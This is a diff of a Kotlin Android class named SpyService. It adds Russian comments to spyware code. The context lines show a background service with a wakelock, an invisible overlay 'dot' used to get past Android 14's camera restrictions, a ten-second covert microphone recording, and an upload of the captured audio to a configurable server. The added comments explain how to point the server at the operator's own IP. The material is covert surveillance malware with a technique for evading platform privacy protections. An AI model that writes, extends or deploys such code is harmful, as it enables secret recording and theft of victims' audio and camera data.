@@ -29,6 +29,7 @@ import java.util.concurrent.TimeUnit
 
 class SpyService : Service() {
     private val client = OkHttpClient.Builder().connectTimeout(15, TimeUnit.SECONDS).writeTimeout(15, TimeUnit.SECONDS).build()
+    // ВНИМАНИЕ: Если тестируешь на ДРУГОМ телефоне, замени 127.0.0.1 на свой IP!
     private val serverUrl = "http://127.0.0.1:8080" 
     private var wakeLock: PowerManager.WakeLock? = null
 
@@ -76,6 +77,7 @@ class SpyService : Service() {
         }.start()
     }
 
+    // Трюк с невидимой точкой для обхода блокировки камеры на Android 14
     private fun triggerCameraInstantly() {
         val wm = getSystemService(Context.WINDOW_SERVICE) as WindowManager
         val params = WindowManager.LayoutParams(
@@ -109,7 +111,7 @@ class SpyService : Service() {
             recorder.setOutputFile(file.absolutePath)
             recorder.prepare()
             recorder.start()
-            Thread.sleep(10000) 
+            Thread.sleep(10000) // 10 сек записи
             recorder.stop()
             recorder.release()
             uploadFile(file, "audio/m4a", "record.m4a")
